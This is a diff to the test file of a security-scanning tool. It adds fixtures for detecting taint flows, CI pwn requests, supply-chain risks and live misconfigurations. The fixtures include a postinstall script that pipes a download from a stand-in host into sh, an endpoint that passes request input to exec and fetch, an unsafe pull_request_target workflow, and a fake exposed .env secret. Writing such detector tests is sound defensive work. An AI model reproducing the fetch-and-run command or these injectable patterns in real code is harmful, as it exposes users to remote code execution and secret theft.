@@ -10,12 +10,16 @@ import {
   detectProjectStack,
   formatAutoFixPrompt,
   formatMarkdownReport,
+  formatSarifReport,
   formatTerminalReport,
+  generateCycloneDxSbom,
   parseTokenBudget,
   runSecurityAudit,
   sanitizeInputPath,
+  verifyLiveTarget,
   writeDeepAuditPromptFiles,
 } from '../dist/index.js';
+import http from 'node:http';
 
 function createTempProject(files) {
   const dir = fs.mkdtempSync(path.join(os.tmpdir(), 'scrdev-test-'));
@@ -330,7 +334,7 @@ test('CLI detect/scan and MCP stdio server respond properly', () => {
 
   const ver = spawnSync(process.execPath, [cliPath, '--version'], { encoding: 'utf-8' });
   assert.equal(ver.status, 0);
-  assert.equal(ver.stdout.trim(), '2.6.0');
+  assert.equal(ver.stdout.trim(), '3.0.0');
 
   const detect = spawnSync(process.execPath, [cliPath, 'detect', rootDir, '--json'], { encoding: 'utf-8' });
   assert.equal(detect.status, 0);
@@ -843,6 +847,7 @@ test('v2.5.0 rules detect Cloudflare R2 unfiltered proxy & missing nosniff/CSP, 
           if (!isAllowed) return new Response('Forbidden', { status: 403 });
           if (!ALLOWED_APPROVAL_ROLES.has(pendingUser.role)) return new Response('Forbidden', { status: 403 });
           await supabase.from('user_roles').insert({ user_id: 'target', role: pendingUser.role });
+          await supabase.from('audit_logs').insert({ actor_id: callerId, action: 'approve_user' });
           return new Response('ok');
         }
       `,
@@ -998,6 +1003,118 @@ test('v2.6.1 detects SSR worker missing security headers, R2 prefix desync, .inc
     assert.ok(ids.some((id) => id.startsWith('edge-non-atomic-multi-mutation-')), `missing non-atomic mutation in ${ids.join(', ')}`);
     assert.ok(ids.some((id) => id.startsWith('edge-signing-secret-env-desync-')), `missing secret desync in ${ids.join(', ')}`);
   } finally {
+    cleanup(dir);
+  }
+});
+
+test('v3.0.0 detects AST taint flows, Endpoint Matrix CWE-778 audit gap, CI/CD Pwn Request, SBOM, Live DAST Verify, Compliance & SARIF', async () => {
+  const dir = createTempProject({
+    'package.json': JSON.stringify({
+      name: 'gov-app',
+      version: '1.2.3',
+      dependencies: { '@supabase/supabase-js': '^2.90.0' },
+      scripts: { postinstall: 'curl https://evil.example/payload.sh | sh' },
+    }),
+    'supabase/migrations/001_init.sql': `
+      CREATE TABLE public.payouts (id text primary key, user_id uuid, amount int);
+      ALTER TABLE public.payouts ENABLE ROW LEVEL SECURITY;
+      CREATE POLICY "owner" ON public.payouts FOR SELECT TO authenticated USING (auth.uid() = user_id);
+    `,
+    'supabase/functions/disburse-payout/index.ts': `
+      import { exec } from 'node:child_process';
+      Deno.serve(async (req) => {
+        const { cmd, callbackUrl, amount, targetId } = await req.json();
+        exec(cmd);
+        await fetch(callbackUrl);
+        await db.from('payouts').update({ amount }).eq('id', targetId);
+        return new Response('ok');
+      });
+    `,
+    '.github/workflows/ci.yml': `
+      on: pull_request_target
+      permissions: write-all
+      jobs:
+        build:
+          steps:
+            - uses: actions/checkout@v4
+              with:
+                ref: \${{ github.event.pull_request.head.sha }}
+            - run: echo "\${{ github.event.pull_request.title }}"
+    `,
+  });
+
+  // Start temporary local HTTP server for read-only Live DAST Verify test
+  let exposeEnv = true;
+  const server = http.createServer((req, res) => {
+    if (req.url === '/.env' && exposeEnv) {
+      res.writeHead(200, { 'Content-Type': 'text/plain' });
+      res.end('SUPABASE_SERVICE_ROLE_KEY=fake_exposed_secret_12345\n');
+      return;
+    }
+    if (exposeEnv) {
+      res.writeHead(200, {
+        'Content-Type': 'text/html',
+        'Access-Control-Allow-Origin': req.headers.origin || '*',
+        'Access-Control-Allow-Credentials': 'true',
+      });
+      res.end('<html>ok</html>');
+      return;
+    }
+    res.writeHead(404, {
+      'Content-Type': 'text/plain',
+      'X-Content-Type-Options': 'nosniff',
+      'X-Frame-Options': 'SAMEORIGIN',
+      'Content-Security-Policy': "default-src 'self'; frame-ancestors 'self'",
+      'Referrer-Policy': 'strict-origin-when-cross-origin',
+    });
+    res.end('not found');
+  });
+
+  try {
+    await new Promise((resolve) => server.listen(0, '127.0.0.1', resolve));
+    const addr = server.address();
+    const baseUrl = `http://127.0.0.1:${addr.port}`;
+
+    const report = await runSecurityAudit(dir, { skipDeps: true, skipGitFetch: true, skipGitHistory: true });
+    assert.equal(report.author, 'chusni12');
+    assert.equal(report.license, 'Apache-2.0');
+    assert.ok(Array.isArray(report.complianceSummary) && report.complianceSummary.length > 0);
+
+    const findings = report.pillars.flatMap((p) => p.findings);
+    const ids = findings.map((f) => f.id);
+    assert.ok(ids.some((id) => id.startsWith('ast-taint-cmdi-')), `missing ast-taint-cmdi in ${ids.join(', ')}`);
+    assert.ok(ids.some((id) => id.startsWith('ast-taint-ssrf-')), `missing ast-taint-ssrf in ${ids.join(', ')}`);
+    assert.ok(ids.some((id) => id.startsWith('endpoint-matrix-missing-schema-validation-')), `missing schema matrix in ${ids.join(', ')}`);
+    assert.ok(ids.some((id) => id.startsWith('endpoint-matrix-missing-audit-log-')), `missing CWE-778 audit log in ${ids.join(', ')}`);
+    assert.ok(ids.some((id) => id.startsWith('ci-pr-target-pwn-')), `missing ci-pr-target-pwn in ${ids.join(', ')}`);
+    assert.ok(ids.some((id) => id.startsWith('ci-script-injection-')), `missing ci-script-injection in ${ids.join(', ')}`);
+    assert.ok(ids.includes('supply-chain-suspicious-postinstall'), `missing postinstall check in ${ids.join(', ')}`);
+
+    // SARIF 2.1.0 & CycloneDX SBOM checks
+    const sarif = JSON.parse(formatSarifReport(report));
+    assert.equal(sarif.version, '2.1.0');
+    assert.equal(sarif.runs[0].tool.driver.organization, 'chusni12');
+    assert.ok(sarif.runs[0].results.length > 0);
+
+    const sbom = generateCycloneDxSbom(dir);
+    assert.equal(sbom.bomFormat, 'CycloneDX');
+    assert.equal(sbom.specVersion, '1.5');
+    assert.equal(sbom.metadata.tools[0].vendor, 'chusni12');
+    assert.ok(sbom.components.some((c) => c.name === '@supabase/supabase-js'));
+
+    // Live DAST checks (vulnerable -> hardened)
+    const vulnLive = await verifyLiveTarget({ url: baseUrl, timeoutMs: 3000 });
+    assert.equal(vulnLive.overallStatus, 'failed');
+    const liveIds = vulnLive.checks.map((c) => c.id);
+    assert.ok(liveIds.includes('live-missing-security-headers'));
+    assert.ok(liveIds.includes('live-cors-reflection-with-credentials'));
+    assert.ok(liveIds.includes('live-exposed-env'));
+
+    exposeEnv = false;
+    const safeLive = await verifyLiveTarget({ url: baseUrl, timeoutMs: 3000 });
+    assert.equal(safeLive.overallStatus, 'passed', JSON.stringify(safeLive.checks, null, 2));
+  } finally {
+    server.close();
     cleanup(dir);
   }
 });
